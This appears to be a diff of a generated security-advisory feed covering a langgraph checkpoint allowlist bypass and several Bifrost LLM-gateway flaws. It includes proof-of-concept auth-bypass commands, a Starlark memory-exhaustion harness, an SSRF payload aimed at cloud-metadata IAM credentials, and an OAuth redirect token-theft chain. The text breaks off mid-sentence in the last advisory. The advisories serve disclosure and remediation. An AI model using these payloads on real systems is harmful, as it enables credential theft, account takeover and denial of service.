@@ -1,8 +1,1155 @@
 {
-  "generatedAt": "2026-12-16T20:19:31.511Z",
+  "generatedAt": "2026-12-17T17:14:20.382Z",
   "lookbackDays": 90,
-  "windowStart": "2026-09-17T20:19:31.511Z",
+  "windowStart": "2026-09-18T17:14:20.382Z",
   "advisories": [
+    {
+      "id": "GHSA-p437-qqcj-92cc",
+      "ghsaId": "GHSA-p437-qqcj-92cc",
+      "cveId": null,
+      "aliases": [],
+      "title": "Legacy JSON checkpoint deserialization bypasses the class allowlist",
+      "summary": "Legacy JSON checkpoint deserialization bypasses the class allowlist",
+      "details": "## Summary\r\n\r\nIn `langgraph-checkpoint` 4.0.1 through 4.4.0, `JsonPlusSerializer` applied `allowed_json_modules` to newer JSON constructors but not to legacy ones. Legacy checkpoint objects could therefore be reconstructed despite a restrictive class allowlist. Strict msgpack settings did not close this JSON path.\r\n\r\nCurrent versions do not write JSON checkpoints, but they still load existing JSON rows. The issue requires someone to write a modified row to the checkpoint store and the application to load that row later.\r\n\r\n## Impact\r\n\r\nOn a deployment using strict deserialization, a modified checkpoint could place a langchain-core object with attacker-chosen constructor arguments into restored graph state. The serializer constructs the object; it does not invoke it. Deployments using the default, permissive msgpack setting are not materially worsened by this bypass.\r\n\r\nThe installed `langchain-core` version affects what else can be reconstructed. Before 1.2.5, legacy secret objects could read environment-variable values into restored state; this does not establish disclosure to the attacker. With `langgraph-checkpoint` 4.0.x and `langchain-core` before 0.3.81, or 1.x before 1.2.5, the reviver also lacked its later class and template restrictions, allowing integration classes to be constructed. Code execution was not demonstrated.\r\n\r\n## Remediation\r\n\r\nUpgrade to `langgraph-checkpoint` 4.4.1 or later. The fix applies `allowed_json_modules` to legacy constructors and disables environment-secret loading in the JSON reviver. To resume older JSON checkpoints containing classes other than messages and documents, explicitly allowlist the required class paths.",
+      "severity": "low",
+      "cvssScore": 2.1,
+      "cvssVector": "CVSS:4.0/AV:N/AC:L/AT:P/PR:H/UI:N/VC:N/VI:L/VA:N/SC:N/SI:N/SA:N",
+      "publishedAt": "2026-12-17T14:24:15Z",
+      "updatedAt": "2026-12-17T14:24:16Z",
+      "withdrawnAt": null,
+      "whatToDo": "No patched version is listed yet.\n- langgraph-checkpoint (PyPI). Affected versions: >= 4.0.1, <= 4.4.0.\nRead the advisory and apply the mitigation it describes.",
+      "affected": [
+        {
+          "projectId": "langgraph",
+          "ecosystem": "PyPI",
+          "packageName": "langgraph-checkpoint",
+          "vulnerableRange": ">= 4.0.1, <= 4.4.0",
+          "fixedVersion": null
+        }
+      ],
+      "references": [
+        "https://github.com/langchain-ai/langgraph/security/advisories/GHSA-p437-qqcj-92cc"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "langgraph"
+      ]
+    },
+    {
+      "id": "GHSA-ch26-q7x6-75x2",
+      "ghsaId": "GHSA-ch26-q7x6-75x2",
+      "cveId": null,
+      "aliases": [],
+      "title": "Authentication enforcement bypass on OpenAI-compatible Realtime endpoints",
+      "summary": "Authentication enforcement bypass on OpenAI-compatible Realtime endpoints",
+      "details": "### Summary\r\n\r\nWhen an operator enables authentication **and** enforces it on inference (`is_enabled = true`, `disable_auth_on_inference = false` — i.e. `enforce_auth_on_inference = true`), Bifrost still lets **completely unauthenticated** requests reach the OpenAI-compatible **Realtime** endpoints (`/v1/realtime`, `/realtime`, `/openai/realtime`, `/openai/v1/realtime`, and the `/realtime/calls` WebRTC paths). The auth middleware short-circuits every realtime path **unconditionally — without consulting the enforcement flag** — and the realtime handler it delegates to never requires the ephemeral `client_secret` the design assumes. An anonymous network client can open a Realtime session and drive LLM inference **on the operator's configured provider keys**, silently defeating the auth control the operator explicitly enabled.\r\n\r\nThis is a **product defect, not a misconfiguration**: it manifests under the exact hardened configuration operators are told to use, and **no configuration value closes it** — the bypass path ignores the enforcement flag entirely.\r\n\r\n### Details\r\n\r\n**Root cause 1 — middleware skips auth for realtime paths unconditionally, before any credential check.**\r\n`transports/bifrost-http/handlers/middlewares.go`, `AuthMiddleware.middleware` (core of `InferenceMiddleware`):\r\n\r\n```go\r\n// ~L869\r\nif shouldSkip(authConfig, url) {          // InferenceMiddleware: shouldSkip == DisableAuthOnInference\r\n    next(ctx); return\r\n}\r\nif isRealtimeTransportEndpoint(string(ctx.Path())) {   // L873 — NOT gated on any enforcement flag\r\n    next(ctx); return                                   // <-- NO auth performed\r\n}\r\n// ... only here does Bearer/Basic/cookie/ticket validation happen ...\r\n```\r\n\r\n`isRealtimeTransportEndpoint` matches the full realtime set built at L674 (`buildRealtimeTransportPathSet` → `integrations.OpenAIRealtimePaths(\"\")`/`(\"/openai\")` and `OpenAIRealtimeWebRTCCallsPaths(...)`). The early return is intended for *transport* — auth is meant to be delegated to an OpenAI-style ephemeral `client_secret` minted by the separate, authenticated `/v1/realtime/client_secrets`. The bug is that the delegation target never enforces the token.\r\n\r\n**Root cause 2 — the Realtime handler never requires the ephemeral client secret.**\r\n`transports/bifrost-http/handlers/wsrealtime.go`, `runRealtimeSession` (~L180):\r\n\r\n```go\r\ntoken := extractRealtimeBearerTokenFromHeader(auth.authorization)\r\nif isRealtimeEphemeralToken(token) {                    // present-and-valid -> restore VK context\r\n    mapping, ok := lookupRealtimeEphemeralKeyMapping(h.handlerStore.GetKVStore(), token)\r\n    if ok { applyRealtimeEphemeralKeyMapping(bifrostCtx, mapping) }\r\n}\r\n// NO else, NO reject — a missing/invalid token simply skips the block and proceeds:\r\nkey, err := h.client.SelectKeyForProviderRequestType(bifrostCtx, schemas.RealtimeRequest, providerKey, model)\r\n// ^ selects the OPERATOR'S configured provider key with no auth context required\r\n```\r\n\r\nThe token is consulted only to *restore virtual-key context if present*. With **no token at all**, execution falls straight through to key selection and the upstream provider session opens on the operator's key.\r\n\r\n**Why this is a code defect, not operator error:** `enforce_auth_on_inference` defaults to `false` (`framework/configstore/tables/clientconfig.go`: `EnforceAuthOnInference bool gorm:\"default:false\"`). An operator who sets it to `true` **still** gets an open realtime surface, because the L873 skip is not gated on that flag. There is no config that closes the hole.\r\n\r\n### PoC\r\n\r\nA deterministic, self-contained Go test drives the **real** `InferenceMiddleware` under the hardened config (`IsEnabled=true, DisableAuthOnInference=false`) and shows the differential. File: `transports/bifrost-http/handlers/realtime_authbypass_poc_test.go`.\r\n\r\n```\r\n$ go test ./handlers/ -run TestPoC_RealtimeAuthBypass_DifferentialAgainstNormalInference -v\r\n\r\n=== RUN   TestPoC_RealtimeAuthBypass_DifferentialAgainstNormalInference\r\n    CONTROL OK: /v1/chat/completions with no auth -> 401 (auth enforcement works for normal inference)\r\n    BYPASS CONFIRMED: /v1/realtime?model=gpt-realtime reached the handler with NO auth (nextCalled=true, status=200)\r\n    BYPASS CONFIRMED: /realtime?model=gpt-realtime reached the handler with NO auth (nextCalled=true, status=200)\r\n    BYPASS CONFIRMED: /openai/v1/realtime?model=gpt-realtime reached the handler with NO auth (nextCalled=true, status=200)\r\n    BYPASS CONFIRMED: /v1/realtime/calls?model=gpt-realtime reached the handler with NO auth (nextCalled=true, status=200)\r\n--- PASS: TestPoC_RealtimeAuthBypass_DifferentialAgainstNormalInference (0.00s)\r\nPASS\r\n```\r\n\r\nThe control line is the crux: **same config, same middleware** — normal inference is `401`, realtime is let through. The bypass is isolated to realtime path handling, not the operator's configuration.\r\n\r\nLive shape against any instance with `enforce_auth_on_inference: true`:\r\n\r\n```bash\r\n# Normal inference is correctly blocked:\r\ncurl -s -o /dev/null -w '%{http_code}\\n' -X POST http://TARGET/v1/chat/completions \\\r\n  -H 'Content-Type: application/json' \\\r\n  -d '{\"model\":\"<provider>/<model>\",\"messages\":[{\"role\":\"user\",\"content\":\"hi\"}]}'\r\n# -> 401\r\n\r\n# Realtime bypasses it — no Authorization header, no ephemeral client_secret:\r\nwscat -c \"ws://TARGET/v1/realtime?model=gpt-realtime\"\r\n# -> 101 Switching Protocols; gateway selects the operator's provider key and relays upstream.\r\n```\r\n\r\n### Impact\r\n\r\nFor any Bifrost instance that enables auth enforcement on inference and is reachable by an attacker (internal network, misconfigured ingress, or an intentionally team-exposed gateway):\r\n\r\n- **Unauthenticated LLM inference on the operator's provider keys** — the attacker presents no credential yet consumes the operator's provider quota / self-hosted compute.\r\n- **Denial of Wallet / capacity exhaustion** — realtime (audio/streaming) is among the most expensive surfaces; unbounded anonymous use maps directly to provider spend or GPU exhaustion for legitimate users.\r\n- **Silent defeat of a deliberately-enabled control** — the operator explicitly set `enforce_auth_on_inference`; realtime ignores it, so the exposure is invisible in the config.\r\n\r\n**CWE-306** Missing Authentication for Critical Function; **CWE-287** Improper Authentication.\r\n\r\n**Remediation:** enforce the ephemeral client secret in `runRealtimeSession` (and the WebRTC `/realtime/calls` path), gated on the same auth-enabled / `enforce_auth_on_inference` state the middleware honors — add the missing `else`/reject branch so a missing/invalid token returns `401`. Also gate the L873 middleware skip itself on the enforcement flag rather than skipping unconditionally.\r\n\r\n---\r\n\r\n## Maintainer resolution (2026-10-02)\r\n\r\nFixed in 6a0496481 (#6759, 2026-09-02) and 575964b5f (#7317, 2026-09-18). Both the WebSocket and WebRTC realtime handlers now run the `enforce_auth_on_inference` gate (`transports/bifrost-http/handlers/realtimeauthgate.go`) before any provider key is selected, so a deployment with inference auth enabled no longer serves unauthenticated realtime sessions on the operator's keys. Ephemeral `ek_*` tokens that are not mapped to a virtual key are forwarded upstream as the caller's own credential, never the operator's. Thank you for the report.",
+      "severity": "medium",
+      "cvssScore": 5.3,
+      "cvssVector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:L",
+      "publishedAt": "2026-12-17T14:18:59Z",
+      "updatedAt": "2026-12-17T14:18:59Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- github.com/maximhq/bifrost/transports/v2 (Go) to 2.2.1 or later. Affected versions: < 2.2.1.\nNo patched version is listed for:\n- github.com/maximhq/bifrost/transports (Go). Affected versions: >= 1.5.0.\nRead the advisory and apply the mitigation it describes.",
+      "affected": [
+        {
+          "projectId": "bifrost",
+          "ecosystem": "Go",
+          "packageName": "github.com/maximhq/bifrost/transports",
+          "vulnerableRange": ">= 1.5.0",
+          "fixedVersion": null
+        },
+        {
+          "projectId": "bifrost",
+          "ecosystem": "Go",
+          "packageName": "github.com/maximhq/bifrost/transports/v2",
+          "vulnerableRange": "< 2.2.1",
+          "fixedVersion": "2.2.1"
+        }
+      ],
+      "references": [
+        "https://github.com/maximhq/bifrost/security/advisories/GHSA-ch26-q7x6-75x2"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "bifrost"
+      ]
+    },
+    {
+      "id": "GHSA-384j-jcc5-7f2g",
+      "ghsaId": "GHSA-384j-jcc5-7f2g",
+      "cveId": "CVE-2026-54536",
+      "aliases": [
+        "CVE-2026-54536"
+      ],
+      "title": "Code Mode (Starlark) executes user-influenced code without CPU or memory limits (denial of service)",
+      "summary": "Code Mode (Starlark) executes user-influenced code without CPU or memory limits (denial of service)",
+      "details": "## Summary\r\n\r\nBifrost’s “Code Mode” lets a model‑driven request execute Starlark code in an embedded interpreter via the `executeToolCode` meta‑tool. The interpreter is invoked with **no execution‑step (CPU) limit and no memory accounting**; the only guard is a wall‑clock context cancel, which cannot interrupt a single large allocation. A single request can therefore allocate enough memory in one statement to exhaust the shared gateway process and deny service to all tenants.\r\n\r\nThe embedded sandbox correctly blocks code‑execution escapes (no `load()`/import, no `exec`/`open`, no Python attribute introspection) — this report is specifically about **resource exhaustion**, not RCE.\r\n\r\n## Severity\r\n\r\n**Medium — CVSS 3.1: 6.5**\r\n`CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H`\r\n\r\n| Metric | Value | Justification |\r\n|---|---|---|\r\n| Attack Vector | Network | Reached through the inference / Code Mode tool path. |\r\n| Attack Complexity | Low | One crafted `executeToolCode` payload. |\r\n| Privileges Required | Low | A request able to invoke Code Mode tools (e.g. a virtual key with a Code Mode MCP client; in agent mode this can be driven by prompt‑injected tool calls). |\r\n| User Interaction | None | — |\r\n| Availability | High | A single statement can OOM the shared gateway, affecting all tenants. |\r\n\r\nIf Code Mode is reachable without authentication in a given deployment, Privileges Required becomes None and the score rises accordingly.\r\n\r\n## Vulnerability details\r\n\r\n`executeCode` builds the interpreter options and runs the user‑influenced code. It wires only a wall‑clock cancel and never sets an execution‑step or memory limit:\r\n\r\n```go\r\n// core/mcp/codemode/starlark/starlark.go (executeCode)\r\n// Step 4: Configure Starlark dialect options for a Python-like experience\r\nstarlarkOpts := &syntax.FileOptions{\r\n    TopLevelControl: true,\r\n    While:           true,\r\n    Set:             true,\r\n    GlobalReassign:  true,\r\n    Recursion:       true,\r\n}\r\n// Step 5: Execute the code\r\nglobals, err := starlark.ExecFileOptions(starlarkOpts, thread, \"code.star\", trimmedCode, predeclared)\r\n```\r\n\r\nThe thread is created with only a print hook and a context‑cancel goroutine:\r\n\r\n```go\r\n// core/mcp/codemode/starlark/starlark.go\r\nthread := &starlark.Thread{ Name: \"codemode\", Print: func(_ *starlark.Thread, msg string) { appendLog(msg) } }\r\nthread.SetLocal(\"context\", timeoutCtx)\r\ngo func() { <-timeoutCtx.Done(); thread.Cancel(timeoutCtx.Err().Error()) }()\r\n```\r\n\r\nThere is **no** call to `thread.SetMaxExecutionSteps(...)` and no allocation budget. The `go.starlark.net` interpreter only enforces a step limit when `SetMaxExecutionSteps` is set, and has no built‑in memory cap; a wall‑clock cancel is checked between steps and cannot interrupt a single large allocation such as `[0] * N`, which materialises `N` elements in one evaluation step.\r\n\r\n## Proof of concept\r\n\r\nThis harness reproduces Bifrost’s exact interpreter configuration — the same `FileOptions` and the same pinned library version — and demonstrates both that escapes are blocked and that there is no CPU/memory limit. It self‑bounds the allocation so it will not crash the test machine.\r\n\r\n```go\r\n// Reproduces Bifrost's Code Mode Starlark configuration (same FileOptions, same pinned\r\n// library) to show: (1) escapes are blocked, (2) there is no step or memory limit.\r\n// Run:\r\n//   mkdir -p ./slpoc && cp this_file ./slpoc/main.go && cd ./slpoc\r\n//   go mod init poc\r\n//   go get go.starlark.net@v0.0.0-20260102030733-3fee463870c9\r\n//   go get golang.org/x/sys/unix && go mod tidy\r\n//   go run .\r\npackage main\r\n\r\nimport (\r\n    \"fmt\"\r\n    \"runtime\"\r\n    \"time\"\r\n\r\n    \"go.starlark.net/starlark\"\r\n    \"go.starlark.net/syntax\"\r\n)\r\n\r\nfunc run(name, code string) {\r\n    opts := &syntax.FileOptions{\r\n        TopLevelControl: true, While: true, Set: true, GlobalReassign: true, Recursion: true,\r\n    }\r\n    th := &starlark.Thread{Name: \"codemode\", Print: func(_ *starlark.Thread, m string) { fmt.Println(\"   [print]\", m) }}\r\n    // NOTE: Bifrost does NOT call th.SetMaxExecutionSteps(...) -> no CPU-step cap.\r\n    start := time.Now()\r\n    _, err := starlark.ExecFileOptions(opts, th, \"code.star\", code, starlark.StringDict{})\r\n    fmt.Printf(\"[%s] err=%v elapsed=%v\\n\", name, err, time.Since(start).Round(time.Millisecond))\r\n}\r\n\r\nfunc main() {\r\n    fmt.Println(\"== sandbox boundary tests ==\")\r\n    run(\"import-os\", `load(\"os\", \"getenv\")`)\r\n    run(\"python-introspection\", `x = (1).__class__`)\r\n    run(\"subprocess-attempt\", `print(exec(\"id\"))`)\r\n    run(\"open-file\", `print(open(\"/etc/passwd\").read())`)\r\n\r\n    fmt.Println(\"\\n== resource-limit tests (no SetMaxExecutionSteps / no mem cap) ==\")\r\n    run(\"cpu-loop-10M\", \"def f():\\n  t=0\\n  for i in range(10000000):\\n    t=t+1\\n  return t\\nresult=f()\")\r\n    var m runtime.MemStats\r\n    runtime.ReadMemStats(&m); before := m.Alloc\r\n    run(\"mem-bomb-5M\", \"result = len([0] * 5000000)\")\r\n    runtime.ReadMemStats(&m)\r\n    fmt.Printf(\"   [heap] grew ~%d MB from a single Starlark statement (no cap enforced)\\n\", (m.Alloc-before)/1024/1024)\r\n}\r\n```\r\n\r\n### Proof of concept — output\r\n\r\n```\r\n== sandbox boundary tests ==\r\n[import-os] err=load not implemented by this application elapsed=0s\r\n[python-introspection] err=int has no .__class__ field or method elapsed=0s\r\n[subprocess-attempt] err=code.star:1:7: undefined: exec elapsed=0s\r\n[open-file] err=code.star:1:7: undefined: open elapsed=0s\r\n\r\n== resource-limit tests (no SetMaxExecutionSteps / no mem cap) ==\r\n[cpu-loop-10M] err=<nil> elapsed=274ms\r\n[mem-bomb-5M] err=<nil> elapsed=33ms\r\n   [heap] grew ~76 MB from a single Starlark statement (no cap enforced)\r\n```\r\n\r\nInterpretation: the first four lines confirm the sandbox blocks escapes (no `load`/`exec`/`open`/introspection). The last lines confirm there is **no** step limit (a 10‑million‑iteration loop runs to completion) and **no** memory limit (a single `[0] * 5000000` statement grows the heap by ~76 MB). Scaling the multiplier — e.g. `[0] * 2000000000` — attempts ~16 GB in one statement and OOM‑kills the shared gateway, denying service to all tenants.\r\n\r\n### Screenshot evidence\r\n\r\nCapture a terminal screenshot of the `go run .` output showing the four blocked‑escape lines, the `[cpu-loop-10M] err=<nil>` line, and the `[heap] grew ~76 MB …` line. \r\n\r\n<img width=\"3846\" height=\"1126\" alt=\"F2\" src=\"https://github.com/user-attachments/assets/4fe58c9f-5c1c-47b1-b129-823cffee0984\" />\r\n\r\n\r\n## Impact (capability delta)\r\n\r\n- **Before:** the ability to issue one Code Mode tool call.\r\n- **After:** the caller can exhaust the shared gateway’s CPU/memory in a single request, denying service to every tenant on the instance. No credentials are read; the impact is availability.\r\n\r\n## Possible questions\r\n\r\n*“Code Mode is sandboxed.”* — It is sandboxed against code‑execution escape, and this report confirms that (escapes are blocked). “Sandboxed” does not, however, provide resource isolation here: the interpreter is run with no step limit and no memory budget, so a single statement can exhaust the host process. The two properties are independent; the missing one is resource limiting.\r\n\r\n## Suggested remediation\r\n\r\n- Call `thread.SetMaxExecutionSteps(...)` with a conservative budget on every Code Mode execution.\r\n- Enforce a memory budget (e.g. run Code Mode in a child process / cgroup with a hard memory limit, or cap allocation‑heavy operations), so a single statement cannot OOM the shared process.\r\n- Consider per‑tenant concurrency/quotas for Code Mode execution.",
+      "severity": "medium",
+      "cvssScore": 6.5,
+      "cvssVector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H",
+      "publishedAt": "2026-12-17T14:18:54Z",
+      "updatedAt": "2026-12-17T14:18:54Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- github.com/maximhq/bifrost/core (Go) to 1.12.0 or later. Affected versions: < 1.12.0.\n- github.com/maximhq/bifrost/transports/v2 (Go) to 2.3.0 or later. Affected versions: < 2.3.0.\nNo patched version is listed for:\n- github.com/maximhq/bifrost/transports (Go). Affected versions: >= 1.4.0.\nRead the advisory and apply the mitigation it describes.",
+      "affected": [
+        {
+          "projectId": "bifrost",
+          "ecosystem": "Go",
+          "packageName": "github.com/maximhq/bifrost/core",
+          "vulnerableRange": "< 1.12.0",
+          "fixedVersion": "1.12.0"
+        },
+        {
+          "projectId": "bifrost",
+          "ecosystem": "Go",
+          "packageName": "github.com/maximhq/bifrost/transports",
+          "vulnerableRange": ">= 1.4.0",
+          "fixedVersion": null
+        },
+        {
+          "projectId": "bifrost",
+          "ecosystem": "Go",
+          "packageName": "github.com/maximhq/bifrost/transports/v2",
+          "vulnerableRange": "< 2.3.0",
+          "fixedVersion": "2.3.0"
+        }
+      ],
+      "references": [
+        "https://github.com/maximhq/bifrost/security/advisories/GHSA-384j-jcc5-7f2g"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "bifrost"
+      ]
+    },
+    {
+      "id": "GHSA-4j49-ch4f-26wq",
+      "ghsaId": "GHSA-4j49-ch4f-26wq",
+      "cveId": "CVE-2026-54534",
+      "aliases": [
+        "CVE-2026-54534"
+      ],
+      "title": "Server-side request forgery via provider base URL configuration",
+      "summary": "Server-side request forgery via provider base URL configuration",
+      "details": "### Summary\r\n\r\nThe provider management API (`POST /api/providers`, `PUT /api/providers/{provider}`) allows an attacker to make the Bifrost server issue HTTP requests to arbitrary internal network addresses with full path control. By default, API authentication is disabled, so any client with network access to the Bifrost server can exploit this without credentials.\r\n\r\nThe `base_url` field in `network_config` is accepted without any validation. On provider creation, the server immediately issues an outbound HTTP request for model discovery by concatenating `base_url + /v1/models`. Because this is string concatenation, an attacker can append a query parameter to neutralize the fixed path suffix (e.g., `base_url=\"http://169.254.169.254/latest/meta-data/iam/security-credentials/role-name?x=\"` produces a request to `http://169.254.169.254/latest/meta-data/iam/security-credentials/role-name?x=/v1/models`), giving full control over the request path.\r\n\r\nThis enables privilege escalation beyond the application boundary: the attacker can reach cloud instance metadata endpoints, internal services, and hosts that are network-isolated from external access.\r\n\r\nA `ValidateExternalURL()` function already exists in the codebase at `core/utils.go` (lines 486-520) that rejects private IP ranges (RFC 1918, link-local, loopback) and localhost. This function is never called in the provider creation or update handlers, indicating that SSRF protection was intended but not implemented.\r\n\r\n### Details\r\n\r\n1. `addProvider()` in `transports/bifrost-http/handlers/providers.go` (line 226) deserializes the request payload including `network_config.base_url` and stores it without SSRF validation (line 287).\r\n2. `reloadProviderAfterCreate()` (line 999) is called immediately after, which calls `modelsManager.ReloadProvider()`.\r\n3. `ReloadProvider()` in `transports/bifrost-http/server/server.go` (line 482) calls `ListModelsRequest()` (line 562), which issues an HTTP GET to `base_url + /v1/models` via the provider's HTTP client.\r\n4. The same `base_url` is used for all subsequent inference requests forwarded through the provider (e.g., `base_url + /v1/chat/completions`).\r\n\r\nThe `updateProvider()` handler (line 354) also accepts `base_url` without validation. Model discovery via `attemptModelDiscovery()` is triggered on update when `is_key_less` is false or when `custom_provider_config` is omitted from the update payload.\r\n\r\n### PoC\r\n\r\n#### Prerequisites\r\n\r\nStart Bifrost with default settings: `go run ./transports/bifrost-http/ -port 8080`. By default, API authentication is disabled and the provider management endpoints are accessible without credentials. If auth is enabled in the deployment, provide valid admin credentials via the appropriate auth header.\r\n\r\n#### 1. Start a listener to observe SSRF requests\r\n\r\n```bash\r\npython3 -c \"\r\nimport http.server, json\r\nclass H(http.server.BaseHTTPRequestHandler):\r\n    def do_GET(self):\r\n        print(f'SSRF: GET {self.path}')\r\n        self.send_response(200); self.end_headers()\r\n        self.wfile.write(json.dumps({'data':[]}).encode())\r\n    def do_POST(self):\r\n        body = self.rfile.read(int(self.headers.get('Content-Length',0)))\r\n        print(f'SSRF: POST {self.path} body={body}')\r\n        self.send_response(200); self.end_headers()\r\n        self.wfile.write(json.dumps({'error':{'message':'probe'}}).encode())\r\nhttp.server.HTTPServer(('127.0.0.1',9998),H).serve_forever()\r\n\" &\r\n```\r\n\r\n#### 2. Create a provider pointing to an internal address\r\n\r\n```bash\r\ncurl -X POST http://localhost:8080/api/providers \\\r\n  -H \"Content-Type: application/json\" \\\r\n  -d '{\r\n    \"provider\": \"ssrf_probe\",\r\n    \"custom_provider_config\": {\"base_provider_type\":\"openai\",\"is_key_less\":true},\r\n    \"network_config\": {\"base_url\":\"http://127.0.0.1:9998\"}\r\n  }'\r\n```\r\n\r\nThe listener immediately shows a model discovery request:\r\n```\r\nSSRF: GET /v1/models\r\n```\r\n\r\nThis confirms that `reloadProviderAfterCreate()` fires an outbound request to the attacker-controlled URL upon provider creation, before any inference request is made.\r\n\r\n#### 3. Demonstrate full path control via query parameter injection\r\n\r\nModel discovery concatenates `base_url + /v1/models`. By appending a query parameter to the base URL, the `/v1/models` suffix becomes a harmless query value instead of part of the path:\r\n\r\n```bash\r\ncurl -X POST http://localhost:8080/api/providers \\\r\n  -H \"Content-Type: application/json\" \\\r\n  -d '{\r\n    \"provider\": \"path_control\",\r\n    \"custom_provider_config\": {\"base_provider_type\":\"openai\",\"is_key_less\":true},\r\n    \"network_config\": {\"base_url\":\"http://127.0.0.1:9998/arbitrary/path?x=\"}\r\n  }'\r\n```\r\n\r\nThe listener receives:\r\n```\r\nGET /arbitrary/path?x=/v1/models\r\n```\r\n\r\nThe request path is `/arbitrary/path`, the attacker has full control. On an AWS instance with IMDSv1 enabled, setting `base_url` to `http://169.254.169.254/latest/meta-data/iam/security-credentials/ROLE_NAME?x=` would make the server request IAM role credentials directly.\r\n\r\n### Impact\r\n\r\n**On default installations, the provider management API requires no authentication** (auth middleware passes through when no auth config exists: see `middlewares.go:792-797`). This means any client with network access to the Bifrost server can exploit this vulnerability without credentials.\r\n\r\nEven on deployments with auth enabled, this vulnerability enables privilege escalation beyond the application boundary:\r\n\r\n- **Cloud credential theft**: Using the query parameter injection technique (Step 3), an attacker can make the server request any path on the cloud metadata service, including `http://169.254.169.254/latest/meta-data/iam/security-credentials/<role>`. On AWS instances with IMDSv1 enabled, this returns temporary IAM credentials that grant access to cloud resources (S3, RDS, etc.), far beyond what a Bifrost administrator is authorized to access.\r\n- **Internal network reconnaissance**: The Bifrost server acts as a proxy into the internal network, allowing the attacker to probe services behind firewalls and VPCs that are not directly reachable from the internet.\r\n\r\nThe existing `ValidateExternalURL()` function confirms that the developers recognized the need for this boundary but it was not wired into the provider handlers.\r\n\r\n### Suggested Fix\r\n\r\nCall `ValidateExternalURL()` on the `base_url` before persisting the provider configuration:\r\n\r\n```go\r\n// In addProvider(), before storing the provider config:\r\nif payload.NetworkConfig != nil && payload.NetworkConfig.BaseURL != \"\" {\r\n    if err := bifrost.ValidateExternalURL(payload.NetworkConfig.BaseURL); err != nil {\r\n        SendError(ctx, fasthttp.StatusBadRequest, fmt.Sprintf(\"invalid base URL: %v\", err))\r\n        return\r\n    }\r\n}\r\n```\r\n\r\nApply the same check in `updateProvider()` before calling `attemptModelDiscovery()`.",
+      "severity": "medium",
+      "cvssScore": 4.1,
+      "cvssVector": "CVSS:3.1/AV:N/AC:L/PR:H/UI:N/S:C/C:L/I:N/A:N",
+      "publishedAt": "2026-12-17T14:18:28Z",
+      "updatedAt": "2026-12-17T14:18:28Z",
+      "withdrawnAt": null,
+      "whatToDo": "Upgrade to a patched release:\n- github.com/maximhq/bifrost/transports/v2 (Go) to 2.3.0 or later. Affected versions: < 2.3.0.\nNo patched version is listed for:\n- github.com/maximhq/bifrost/transports (Go). Affected versions: >= 1.3.27.\nRead the advisory and apply the mitigation it describes.",
+      "affected": [
+        {
+          "projectId": "bifrost",
+          "ecosystem": "Go",
+          "packageName": "github.com/maximhq/bifrost/transports",
+          "vulnerableRange": ">= 1.3.27",
+          "fixedVersion": null
+        },
+        {
+          "projectId": "bifrost",
+          "ecosystem": "Go",
+          "packageName": "github.com/maximhq/bifrost/transports/v2",
+          "vulnerableRange": "< 2.3.0",
+          "fixedVersion": "2.3.0"
+        }
+      ],
+      "references": [
+        "https://github.com/maximhq/bifrost/security/advisories/GHSA-4j49-ch4f-26wq"
+      ],
+      "sources": [
+        "github"
+      ],
+      "advisoryType": null,
+      "projectIds": [
+        "bifrost"
+      ]
+    },
+    {
+      "id": "GHSA-hg8m-cwc4-9587",
+      "ghsaId": "GHSA-hg8m-cwc4-9587",
+      "cveId": "CVE-2026-54537",
+      "aliases": [
+        "CVE-2026-54537"
+      ],
+      "title": "OAuth dynamic client registration accepts arbitrary redirect URIs without validation",
+      "summary": "OAuth dynamic client registration accepts arbitrary redirect URIs without validation",
+      "details": "### Description\r\nAn unauthenticated attacker can steal OAuth access tokens for any Bifrost user by exploiting missing redirect URI validation in the dynamic client registration endpoint.\r\n\r\nThe per-user OAuth dynamic client registration endpoint (`POST /api/oauth/per-user/register`) is unauthenticated and accepts arbitrary values in the `redirect_uris` field, including attacker-controlled domains, `javascript:`, and `data:` URIs, without any scheme, hostname, or format validation.\r\n\r\nThe authorization endpoint (`handleAuthorize`) does verify that the `redirect_uri` parameter matches one of the URIs stored during client registration. However, since the attacker performed the registration, they control which URIs are in the stored list. This check passes trivially for the attacker's own malicious URI.\r\n\r\nAdditionally, the consent pages never display the redirect destination to the user. The victim completes the entire flow with no indication of where they will be sent afterward.\r\n\r\nThe complete attack chain requires no authentication and no privileged access:\r\n\r\n1. Attacker registers an OAuth client with an attacker-controlled `redirect_uri` (unauthenticated)\r\n2. Attacker sends the victim a link to the legitimate Bifrost authorization endpoint, using the attacker's `client_id`\r\n3. Victim clicks the link, sees Bifrost's legitimate consent page, and approves\r\n4. Bifrost redirects the victim to the attacker's server with a valid authorization code\r\n5. Attacker exchanges the code for an access token and impersonates the victim\r\n\r\n### Details\r\nIn `transports/bifrost-http/handlers/oauth2_per_user.go`, the `handleDynamicClientRegistration` function (line 54) only checks that the `redirect_uris` array is non-empty:\r\n\r\n```go\r\nvar req struct {\r\n    ClientName   string   `json:\"client_name\"`\r\n    RedirectURIs []string `json:\"redirect_uris\"`\r\n    // ...\r\n}\r\nif len(req.RedirectURIs) == 0 {\r\n    SendError(ctx, fasthttp.StatusBadRequest, \"redirect_uris is required\")\r\n    return\r\n}\r\n```\r\n\r\nThe only validation is that the array is non-empty. The values are stored directly to the database without any URI scheme, hostname, or format validation (lines 88-101).\r\n\r\nThe per-user OAuth routes are registered without auth middleware in `transports/bifrost-http/server/server.go` (lines 1120-1121):\r\n\r\n```go\r\nperUserOAuthHandler := handlers.NewPerUserOAuthHandler(s.Config)\r\nperUserOAuthHandler.RegisterRoutes(s.Router)\r\n```\r\n\r\nCompare with other handlers on lines 1112-1116 which pass `middlewares...` for authentication.\r\n\r\n### PoC\r\n#### Prerequisites\r\nBifrost must have at least one MCP client with `auth_type: \"per_user_oauth\"` configured. Without this, the OAuth endpoints return 404 (`handleDynamicClientRegistration` checks `len(h.store.GetPerUserOAuthMCPClients()) == 0` at `oauth2_per_user.go:60`).\r\n\r\nAny production or staging deployment that uses per-user 